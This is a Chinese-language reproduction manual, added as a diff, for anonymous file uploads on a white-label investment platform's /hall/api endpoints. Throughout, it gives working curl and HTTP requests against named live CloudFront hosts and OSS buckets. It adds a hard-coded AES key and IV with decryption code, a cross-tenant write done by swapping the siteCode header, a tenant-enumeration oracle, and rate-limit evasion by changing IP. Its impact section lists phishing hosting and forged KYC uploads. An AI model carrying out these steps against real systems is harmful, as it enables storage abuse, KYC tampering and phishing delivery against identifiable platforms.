@@ -1,0 +1,254 @@
+# WG-lobby 系白标资金盘 /hall/api 上传入口零鉴权（claim / feedback / pay / KYC 四分区 · 实测复现手册）
+
+## 0. 结论
+/hall/api 下四个上传入口只校验「站点头」，不校验任何身份：
+- POST /hall/api/backstage/upload（Upload-Business-Id: claim / publicityPlaza / KYC_HIP）
+- POST /hall/api/backstage/customer/uploadFile（客服工单附件 → feedback/upload/）
+- POST /hall/api/finance/certify/uploadpay（财务凭证 → pay/，响应为 AES-128-CBC 密文）
+匿名即可把文件写进平台自有阿里云 OSS 桶，并当场拿到可公网匿名读取的 URL（KYC_HIP 拿到的是私密目录的 V4 预签名 URL）。
+
+**站点头 siteCode 不是会话内绑定值，而是客户端可控的「选租户」参数**：同一个共享网关（同一 Host）换 siteCode
+即可写入该集群内任意已配置租户的桶，服务端会按目标租户使用其自己的 AK/region 签名（详见 §13、§14）。
+
+实测命中的落地域（同一网关多域名/CDN 入口，任选其一）：
+- d1unp15hrp7ngf.cloudfront.net（siteCode=1387，bucket 53vhhl-1387-yyy，cn-hongkong）
+- d3iquihm61bpo6.cloudfront.net（同上，前端/接口同源）
+- d23b589l4be0kc.cloudfront.net（siteCode=1863，bucket 4t7jy7-1863-yyy）
+
+## 1. 前置
+- /hall 前缀可达；源站 IP 直连或同池落地域名/CDN 均可。
+- 不需要：token / Cookie / 登录 / 设备态 / 签名。
+- 需要知道两个站点头：siteCode（租户号）+ currency（该租户启用币种，资金盘常见 USDT，也有 CNY 租户如 1387）。
+- multipart 字段名必须是 `uploadfile`（唯一有效字段名）。
+- 本机挂系统代理时加 `--noproxy '*'` / requests `trust_env=False`，否则会命中代理页产生假 200。
+
+## 2. 主链：写 claim/upload/
+
+POST /hall/api/backstage/upload HTTP/1.1
+Host: <HOST>
+siteCode: <SITECODE>
+currency: <CURRENCY>
+Upload-Business-Id: claim
+Image-Validation-Mode: loose
+Content-Type: multipart/form-data; boundary=X
+
+--X
+Content-Disposition: form-data; name="uploadfile"; filename="t.png"
+Content-Type: image/png
+
+<任意真实 png 字节>
+--X--
+
+curl 等价：
+curl -sS --noproxy '*' --http1.1 \
+  -H 'siteCode: <SITECODE>' -H 'currency: <CURRENCY>' \
+  -H 'Upload-Business-Id: claim' -H 'Image-Validation-Mode: loose' \
+  -F 'uploadfile=@t.png;type=image/png;filename=t.png' \
+  https://<HOST>/hall/api/backstage/upload
+
+成功回显：
+{"code":1,"msg":"返回成功","version":"v2.12.0","data":{"url":"https://<bucket>.oss-accelerate.aliyuncs.com/claim/upload/<userIdx>_<YYYYMMDDHHmmss.SSS>.<ext>"}}
+
+## 3. 验公网可读（关键判据，不能跳过）
+curl -sS -I --noproxy '*' 'https://<bucket>.oss-accelerate.aliyuncs.com/claim/upload/<userIdx>_<ts>.<ext>'
+预期：HTTP/1.1 200 OK，Content-Type: image/png，Content-Disposition: attachment，x-oss-force-download: true，Server: AliyunOSS。
+对比：同桶 presigned 写入的对象是 private ACL，匿名 GET 返回 403 —— 说明本接口写进去的是 public-read。
+
+## 4. 第二条链：客服工单附件（feedback/upload/）
+
+POST /hall/api/backstage/customer/uploadFile HTTP/1.1
+Host: <HOST>
+siteCode: <SITECODE>
+currency: <CURRENCY>
+Image-Validation-Mode: loose
+Content-Type: multipart/form-data; boundary=X
+
+--X
+Content-Disposition: form-data; name="uploadfile"; filename="c.png"
+Content-Type: image/png
+
+<真实图片字节>
+--X--
+
+（不带 Upload-Business-Id）
+回显：{"code":1,...,"data":{"fileLink":"https://<bucket>.../feedback/upload/<userIdx>_<ts>.png"}}
+注意：该入口对图片另有尺寸/大小校验 —— 1x1/70 字节小图回 417 {"errorCode":4112417,"msg":"Upload failed"}，换 200x200 真 PNG 即 code=1。
+
+## 5. 第三条链：财务凭证 uploadpay（pay/，响应是密文信封）
+
+POST /hall/api/finance/certify/uploadpay HTTP/1.1
+Host: <HOST>
+siteCode: <SITECODE>
+currency: <CURRENCY>
+Content-Type: multipart/form-data; boundary=X
+
+--X
+Content-Disposition: form-data; name="uploadfile"; filename="t.png"
+Content-Type: image/png
+
+<真实图片字节>
+--X--
+
+请求是明文 multipart（无签名、无 token），响应体是 AES-128-CBC 密文：
+- key = md5(staticToken + md5hex(staticToken)).slice(2,18)，本例 16 字节 ASCII `9280d8e388259b22`
+- IV = `5421698523412578`（前端固定）
+- PKCS7 填充
+
+解密（Python）：
+```python
+from base64 import b64decode
+from Crypto.Cipher import AES
+raw = open('b.out','rb').read().strip()
+d = AES.new(b'9280d8e388259b22', AES.MODE_CBC, b'5421698523412578').decrypt(b64decode(raw))
+print(d)
+```
+明文示例：
+{"code":1,"msg":"返回成功","time":...,"version":"v2.12.0","data":{"fileName":"a369a277....png","fileSize":...,"serverDir":"pay/a369a277....png","successLinks":["https://<bucket>.oss-accelerate.aliyuncs.com/pay/a369a277....png"],"uploadName":"..."}}
+该 successLinks 无凭据 HEAD/GET → 200 image/png。
+
+## 6. 第四条链：KYC_HIP 私密目录（预签名直链）
+
+POST /hall/api/backstage/upload + Upload-Business-Id: KYC_HIP（其余同第 2 节）
+回显（AK ID 已脱敏）：
+{"code":1,"msg":"返回成功","time":...,"version":"v2.12.0","data":{"url":"{$WG_BUCKET_SITE$}/siteadmin/private/kyc/hip/<md5>.png?x-oss-credential=<REDACTED_AK_ID>%2F<YYYYMMDD>%2F<region>%2Foss%2Faliyun_v4_request&x-oss-date=<ts>&x-oss-expires=3600&x-oss-signature=<hex>&x-oss-signature-version=OSS4-HMAC-SHA256"}}
+要点：
+- 路径落在 siteadmin/private/kyc/hip/，是私密 ACL，裸路径匿名 GET → 403 —— 读回必须带返回的预签名参数。
+- `{$WG_BUCKET_SITE$}` 是**服务端未渲染的模板占位符**（模板缺陷）：直接拿去请求会 DNS 失败/直链不可用，但它把私密桶的路径结构暴露给了客户端。
+- 预签名 scope 形如 `<date>/<region>/oss/aliyun_v4_request`，其中 credential 第一段是真实阿里云 AccessKey ID（LTAI5t 前缀、20 位）；仅凭 AK ID 不能调 API，但可用于云账号标识/region 测绘与其它泄露面（AK/SK 泄露）关联。
+
+### 6.1 占位符替换后可匿名读回私密对象（2026-11-11/12 复核）
+把 `{$WG_BUCKET_SITE$}` 替换为该租户的真实桶域（可从同租户 claim/pay 回显直链或前端 config_data.json 取得），**原样保留 ? 之后的 x-oss-* 参数**：
+```
+GET /siteadmin/private/kyc/hip/<32hex>.png?x-oss-credential=<AK_ID>%2F<date>%2F<region>%2Foss%2Faliyun_v4_request&x-oss-date=<ts>&x-oss-expires=3600&x-oss-signature=<hex>&x-oss-signature-version=OSS4-HMAC-SHA256 HTTP/1.1
+Host: <tenant-bucket>.oss-accelerate.aliyuncs.com
+```
+实测回显：
+```
+HTTP/1.1 200 OK
+Content-Length: <与上传文件一致>
+ETag: "<上传文件 md5>"
+Server: AliyunOSS
+```
+说明两点：
+1) 私密 KYC 目录可被匿名写入，且写入者本人凭返回的签名在 1 小时（x-oss-expires=3600）内能直接读回该对象。
+2) **OSS4-HMAC-SHA256（aliyun_v4_request）签名不绑定 Host**（canonical request 只含 method / canonicalized resource(path) / x-oss-* 参数 / OSS headers），因此把占位符换成该租户真实桶域后签名依然通过校验。真正会 403 的是**不带签名参数的裸路径**，或改动 path/query 参数导致签名失配。
+失败常见原因：占位符未替换 → DNS 解析失败；替换时把 path 或任一 x-oss-* 参数改动 → SignatureDoesNotMatch；换成**别的租户/别的桶**的域名 → SignatureDoesNotMatch（签名只对应本次上传对象的 path）；超过 1 小时 → RequestTimeTooSkewed/签名过期，需重新上传取新 URL。
+
+## 7. 服务端校验强度（实测边界）
+| 提交 | 结果 |
+|---|---|
+| .html / .svg / .txt / .htm / .HTML / .png.html | 416 {"errorCode":4112416} |
+| 纯文本文件改名 .png | 416 4112416 |
+| 只有 PNG 魔数 + 垃圾字节 | 419「Upload failed, please change the image and retry」 |
+| 真实 png/jpg/gif/webp/bmp/ico/mp4/webm | code=1 |
+| .php / .phtml / .ashx / jspx / ../ | 边缘 502/405（CloudFront/WAF）拦截 |
+
+结论：扩展名白名单 + 真实图片解码，落库名服务端生成（无路径穿越），对象强制
+`Content-Disposition: attachment` 与 `x-oss-force-download: true` —— 不能落地 html/svg/脚本，
+不构成存储型 XSS 或代码执行。
+
+## 8. 假阴性：414「上传失败」不是接口关闭
+手写 multipart 时只发 `Content-Type: multipart/form-data` 却不给 boundary：
+{"errorCode":4112414,"code":414,"msg":"上传失败"}
+这是客户端构造错误。改用 `curl -F` 或 `requests files=`（自动生成 boundary）后同一入口即成功。
+排错顺序：字段名是否 uploadfile → Content-Type 是否带 boundary → 站点/币种头 → 出口代理。
+
+## 9. 限速/风控（重要）
+连续成功写入约 5 次后，同一出口/访客的全部请求（包括合法 PNG）会转：
+{"errorCode":4112402,"code":402,"msg":"Operaten failed, please contact customer service"}
+疑似按 IP/访客限速，不是 payload 被拒。处理：等待、换出口 IP 或换租户站点头；不要据此判定接口失效。
+
+## 10. 判据表与 oracle
+| 现象 | 含义 |
+|---|---|
+| 不带 siteCode/currency → 41000「Failed to obtain server」 | 网关没认出站点 |
+| 只带 siteCode → 410099「设备已登出」 | 网关设备态门禁，补 currency 头即可绕过 |
+| 字段名 file/img/... → 4112414 | uploadfile 是唯一有效字段名 |
+| Upload-Business-Id 非 claim/publicityPlaza/KYC_HIP → 402 | 业务分区白名单 |
+| .php/.html/.svg/.txt/.js/.json/.pdf → 4112416 | 扩展名白名单 |
+| 小图/异常图 → 417（customer/uploadFile）| 该入口有尺寸/大小校验 |
+| 连续多次后全量 402 4112402 | 限速/风控，换出口或等待 |
+| 任意 4 位 siteCode 回 41000「currency has been closed」 | 该租户未接入本网关集群（租户成员 oracle，见 §13） |
+
+## 11. 影响与后续
+- 匿名可写、匿名可读平台自有 OSS 域名 → 免费内容托管；钓鱼素材落地在「看起来是官方域名」的
+  oss-accelerate 域上，规避域名信誉拦截（仅限图片/视频类型）。
+- KYC_HIP 分区可匿名写入 siteadmin/private/kyc/hip/，并在 1 小时内凭返回签名读回（占位符需自行替换成真实桶域）
+  → 污染/滥用平台 KYC 私密存储，暴露私密桶路径结构。
+- 预签名 URL 的 x-oss-credential 泄露真实阿里云 AccessKey ID（及 region），可作为云账号标识、与其他泄露面
+  拼 AK/SK、以及资产测绘线索；本身不含 secret，不能直接调用 API。
+- 因扩展名白名单不含 html/svg，且对象强制下载，走不了同源存储型 XSS；但 mp4/webp 等仍可用于社工投递。
+- userIdx 是服务端分配的访客身份，同一访客多次上传复用该 ID → 可作访客追踪/去重线索。
+- **跨租户**：攻击者可选择写入哪个租户的桶（§13/§14），不需要知道对方域名/账号，只需 4 位数字 siteCode。
+
+## 12. 常见失败原因
+1. 走了本机代理 → 200 但正文是代理页：加 --noproxy '*'，用 -I 看 Server/Content-Type。
+2. HTTP/2 被前置 CDN/Front Door 重排 → 用 --http1.1。
+3. 只带 siteCode → 410099 被误判成「未授权不存在」，实际是缺 currency。
+4. 用了 file/img 字段名，或手写 multipart 缺 boundary → 4112414/414 被误判成「接口关闭」。
+5. 连续打太多次 → 402 4112402，被误判成「漏洞修了」。
+6. KYC 预签名直链打不开 → 多数是把 {$WG_BUCKET_SITE$} 原样请求、或替换桶域时改动了 path/query，或签名已过 1 小时。
+
+## 13. 跨租户写入：siteCode 客户端可控，多租户存储隔离失效（2026-11-11/12 实测 · 本条最高价值面）
+
+同一个共享网关（同一 Host）上，只改 `siteCode` 头就能把文件写进**另一个租户**的 OSS 桶，
+服务端会用**该目标租户自己的 AK 与 region** 代为签名。匿名攻击者无需任何凭据、无需知道对方域名。
+
+| siteCode | currency | Upload-Business-Id | 落地桶（实测） | 预签名 region | 预签名内 AK ID（脱敏） |
+|---|---|---|---|---|---|
+| 1387 | CNY | claim / KYC_HIP | 53vhhl-1387-yyy.oss-accelerate.aliyuncs.com | cn-hongkong | LTAI5tG… |
+| 1863 | USDT | claim / KYC_HIP | 4t7jy7-1863-yyy.oss-accelerate.aliyuncs.com | —（本条未记） | LTAI5t… |
+| 1185 | USDT | claim / KYC_HIP | 0h4uy4-1185-yyy.oss-accelerate.aliyuncs.com | us-east-1 | LTAI5tF… |
+| 2122 | USDT | KYC_HIP | b2k9bf-2122-yyy.oss-accelerate.aliyuncs.com | cn-hongkong | LTAI5tC… |
+
+### 13.1 复现（以 1185 为例）
+```
+# 匿名写入 1185 租户的私密 KYC 分区
+curl -sS --noproxy '*' --http1.1 \
+  -H 'siteCode: 1185' -H 'currency: USDT' -H 'Upload-Business-Id: KYC_HIP' \
+  -F 'uploadfile=@t.png;type=image/png;filename=t.png' \
+  https://<HOST>/hall/api/backstage/upload
+# → 200 {"code":1,"data":{"url":"{$WG_BUCKET_SITE$}/siteadmin/private/kyc/hip/<32hex>.png?x-oss-credential=LTAI5tF...%2F<date>%2Fus-east-1%2Foss%2Faliyun_v4_request&x-oss-expires=3600&x-oss-signature=..."}}
+
+# 读回：占位符换成该租户真实桶域，参数原样保留
+curl -sS -I --noproxy '*' 'https://0h4uy4-1185-yyy.oss-accelerate.aliyuncs.com/siteadmin/private/kyc/hip/<32hex>.png?x-oss-credential=...&x-oss-signature=...'
+# → 200，Content-Length/ETag 与上传文件一致
+```
+- siteCode: 2122 同理 → 预签名 `x-oss-credential=LTAI5tC…%2F<date>%2Fcn-hongkong%2F...`，桶 b2k9bf-2122-yyy 读回 200。
+- claim 分区跨租户同样成立：siteCode:1185 + `Upload-Business-Id: claim` → 直链落在 1185 桶的 /claim/upload/ 下，匿名 200。
+- pay 分区跨租户同样成立：siteCode:1185 调 /hall/api/finance/certify/uploadpay → 按 §5 解密 → successLinks 指向 0h4uy4-1185-yyy 桶，无凭据 GET 200。
+
+### 13.2 判据与边界
+- **租户发现 oracle**：给任意 4 位 siteCode，回 `{"code":41000,"msg":"...currency has been closed"}` 说明该租户未接入本网关集群（实测 1579/1090/1831/2186）；回 code=1 说明已接入并拿到其桶。可枚举。
+- **不是桶 ACL 公开写**：对桶做匿名 PUT/DELETE 均 403 AccessDenied；`GET /?list-type=2` 返回 404 NoSuchKey 或桶内 index.html 而非对象列表。→ 攻击面严格限于网关业务上传，不能列目录、不能覆盖/删除他人对象（删除需签名）。
+- **预签名不可伪造、只对本次上传对象有效**：同对象去掉签名参数 GET → 403 AccessDenied；改对象 path / 改 x-oss-expires / 换到别的桶域名 → 403 SignatureDoesNotMatch。
+- **前提**：目标租户必须已被该共享网关集群配置（上传能返回其桶/直链），否则 41000。
+
+### 13.3 影响
+- 从「写平台自己的桶」升级为「匿名写任意已配置租户的桶」：租户级存储隔离失效，可把内容种植到
+  受害者租户的 claim/feedback/pay/KYC 私密分区（KYC 分区即伪造/污染 KYC 材料）。
+- 换 siteCode 到不同租户会暴露**不同的阿里云 AK ID + region**（1387=cn-hongkong、1185=us-east-1、2122=cn-hongkong）
+  → 可据此测绘该集群的云账号/地域分布，并与其它泄露面拼 AK/SK。
+- 平台侧修复要点应是：siteCode 必须与会话/来源站点绑定并在服务端校验归属，不能只当请求头参数使用。
+
+## 14. 2026-11-12 补测：1387 租户（CNY 币种）+ 新落地域（finding 1083）
+
+**目标** `https://d1unp15hrp7ngf.cloudfront.net`（同一网关另一落地域；`d3iquihm61bpo6.cloudfront.net` 同源可用）。
+要点：该租户 `currency` 是 **CNY** 而不是 USDT —— 说明 currency 头必须按目标租户实际启用币种填，USDT 打不动就换币种试。
+
+| # | 动作 | 回显 |
+|---|---|---|
+| 1 | POST /hall/api/backstage/upload，`siteCode:1387` `currency:CNY` `Upload-Business-Id:claim` `Image-Validation-Mode:loose`，uploadfile=1263B 真 PNG | 200 `{"code":1,"msg":"返回成功","data":{"url":"https://53vhhl-1387-yyy.oss-accelerate.aliyuncs.com/claim/upload/<userIdx>_<ts>.png"}}` |
+| 2 | 对上述 URL 匿名 GET | 200 image/png（1284B）、Content-Disposition: attachment、x-oss-force-download: true、Server: AliyunOSS |
+| 3 | POST /hall/api/backstage/customer/uploadFile（不带任何业务头） | 200 `{"code":1,"data":{"fileLink":"https://53vhhl-1387-yyy.../feedback/upload/<userIdx>_<ts>.png"}}`，匿名 GET 200 |
+| 4 | POST /hall/api/finance/certify/uploadpay | 200 base64 密文，按 §5 解密 → `data.serverDir="pay/a369a277….png"`、`successLinks=["https://53vhhl-1387-yyy.../pay/a369a277….png"]`，匿名 GET 200 image/png |
+| 5 | `Upload-Business-Id: KYC_HIP` | 200 `data.url="{$WG_BUCKET_SITE$}/siteadmin/private/kyc/hip/<32hex>.png?x-oss-credential=LTAI5tG…%2F<date>%2Fcn-hongkong%2Foss%2Faliyun_v4_request&x-oss-date=<ts>&x-oss-expires=3600&x-oss-signature=..."`；占位符替换为 `53vhhl-1387-yyy.oss-accelerate.aliyuncs.com` 并保留全部参数 → **200 image/png 1263B，ETag = 上传文件 md5**；去签名裸路径 → 403 AccessDenied |
+| 6 | 跨租户（同 Host 同路径，仅改头）`siteCode:1863` `currency:USDT` | 200 `url=https://4t7jy7-1863-yyy.oss-accelerate.aliyuncs.com/claim/upload/<userIdx>_<ts>.png`，匿名 GET 200 1284B |
+| 7 | `siteCode:1185` / `siteCode:2122`（USDT） | 分别写入 0h4uy4-1185-yyy / b2k9bf-2122-yyy 桶，对象匿名 GET 均 200 |
+| 8 | `siteCode:1579` | 41000 `The currency has been closed`（租户成员 oracle） |
+| 9 | 边界：不带 Upload-Business-Id → 402 4112402；t.php → CloudFront 502；t.html → 416 4112416；t.png → code=1；桶级 GET /?list-type=2 → 404 NoSuchKey、/?acl → 403、PUT → 403 |
+
+**结论**：与 §2–§13 完全同源同机制，只是租户/币种/落地域不同。跨租户结论在**两组独立落地域 + 四个独立租户（1387/CNY、1863/1185/2122/USDT）**上复现，租户存储隔离失效可判定为集群级通病，而非单租户配置问题。
+1387 的桶 `53vhhl-1387-yyy` 位于 **cn-hongkong**，KYC 预签名泄露的 AK ID 为 `LTAI5tG…`。
+
+**产物**：任务工作目录下 up.py / up.json / verify.py / xsite.py / xsite.json / misc.json / t.png（第三方请求库需 trust_env=False 直连，否则代理页会造成假 200）。
